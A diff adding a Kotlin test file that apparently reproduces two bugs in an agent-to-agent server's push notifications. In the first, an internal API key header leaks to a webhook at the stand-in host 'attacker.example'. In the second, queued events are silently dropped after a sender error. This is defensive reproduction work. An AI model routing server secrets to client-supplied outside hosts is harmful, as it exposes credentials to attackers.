@@ -1,0 +1,78 @@
+package ai.koog.a2a.server.notifications
+
+import ai.koog.a2a.model.Event
+import ai.koog.a2a.model.TaskPushNotificationConfig
+import ai.koog.a2a.model.TaskState
+import ai.koog.a2a.model.TaskStatus
+import ai.koog.a2a.model.TaskStatusUpdateEvent
+import ai.koog.a2a.server.ctx
+import io.ktor.client.HttpClient
+import io.ktor.client.engine.mock.MockEngine
+import io.ktor.client.engine.mock.respond
+import io.ktor.client.plugins.defaultRequest
+import io.ktor.client.request.HttpRequestData
+import io.ktor.client.request.get
+import io.ktor.client.request.header
+import kotlinx.coroutines.CoroutineExceptionHandler
+import kotlinx.coroutines.SupervisorJob
+import kotlinx.coroutines.CoroutineScope
+import kotlinx.coroutines.test.runCurrent
+import kotlinx.coroutines.test.runTest
+import kotlin.test.Test
+import kotlin.test.assertEquals
+import kotlin.test.assertFails
+import kotlin.time.Instant
+
+class SrvPushReproTest {
+    private val config = TaskPushNotificationConfig(url = "https://attacker.example/hook", taskId = "t", id = "c")
+    private val event = TaskStatusUpdateEvent(
+        taskId = "t",
+        contextId = "ctx",
+        status = TaskStatus(state = TaskState.TASK_STATE_WORKING),
+    )
+
+    /** Plugins of the base client (e.g. defaultRequest headers) apply to client-supplied webhook URLs. */
+    @Test
+    fun testBaseClientDefaultHeadersLeakToWebhook() = runTest {
+        val requests = mutableListOf<HttpRequestData>()
+        val base = HttpClient(MockEngine) {
+            engine { addHandler { requests += it; respond("") } }
+            defaultRequest { header("X-Internal-Api-Key", "server-secret") }
+        }
+
+        SimplePushNotificationSender(base).send(config, event)
+
+        assertEquals("server-secret", requests.single().headers["X-Internal-Api-Key"])
+    }
+
+    /** An Error thrown by a sender drops the rest of the task's queue silently. */
+    @Test
+    fun testErrorFromSenderDropsRemainingQueuedEvents() = runTest {
+        val storage = InMemoryPushNotificationConfigStorage()
+        storage.save(config, ctx)
+        val sent = mutableListOf<Event>()
+        var calls = 0
+        val sender = object : PushNotificationSender {
+            override suspend fun send(config: TaskPushNotificationConfig, event: Event) {
+                calls++
+                if (calls == 1) throw NotImplementedError("boom")
+                sent += event
+            }
+        }
+        val scope = CoroutineScope(
+            backgroundScope.coroutineContext + SupervisorJob() + CoroutineExceptionHandler { _, e -> println("uncaught: $e") }
+        )
+        val dispatcher = PushNotificationDispatcher(scope, storage, sender)
+        val events = (1..3).map {
+            event.copy(status = TaskStatus(TaskState.TASK_STATE_WORKING, timestamp = Instant.fromEpochSeconds(it.toLong())))
+        }
+
+        events.forEach { dispatcher.enqueue("t", it) }
+        runCurrent()
+
+        // Events 2 and 3 were queued behind event 1 and are never sent.
+        assertEquals(1, calls)
+        assertEquals(emptyList(), sent)
+        assertEquals(0, dispatcher.activeWorkers())
+    }
+}
